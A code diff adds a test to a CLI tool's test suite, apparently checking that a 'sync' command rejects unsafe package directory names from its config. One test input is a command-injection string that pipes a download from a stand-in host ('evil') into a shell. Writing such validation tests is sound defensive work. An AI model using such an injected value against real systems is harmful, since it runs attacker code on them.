@@ -394,6 +394,22 @@ describe('izzy-ds sync', { timeout: 60_000 }, () => {
     expect((await readPlan(c.root)).next).toEqual([`${await cliCommand(c.root, '.')} apply`]);
   });
 
+  // PR #21 review, area 3: sync gates the config's packageDir as init does, before it reaches a printed command
+  it("refuses a config packageDir detect's gate refuses, before any fetch, and writes nothing", async () => {
+    for (const dir of ['web app', 'a;curl evil|sh;b', '-web']) {
+      const c = consumer();
+      const config = JSON.parse(fs.readFileSync(path.join(c.root, CONFIG_PATH), 'utf8')) as Record<string, unknown>;
+      write(c.root, CONFIG_PATH, JSON.stringify({ ...config, packageDir: dir }, null, 2) + '\n'); // test input
+      fs.mkdirSync(path.join(c.root, dir, 'node_modules/izzy-ds'), { recursive: true }); // izzy-ds there at this version
+      write(c.root, `${dir}/node_modules/izzy-ds/package.json`, JSON.stringify({ name: 'izzy-ds', version: kitVersion() }));
+      const planned = await sync(c);
+      expect(planned.code).toBe(2);
+      expect(planned.io.stderr.join('')).toContain(`must be '.' or a relative path whose segments use only letters, digits, '.', '_' and '-' (in ${CONFIG_PATH})`);
+      expect(planned.io.stdout.join('')).toBe('');
+      expect(fs.existsSync(path.join(c.root, '.izzy-ds/plan.json'))).toBe(false);
+    }
+  });
+
   it('is for consumer repositories only', async () => {
     for (const role of ['home', 'both']) {
       const root = tempDir('izzy-ds-home-role-');
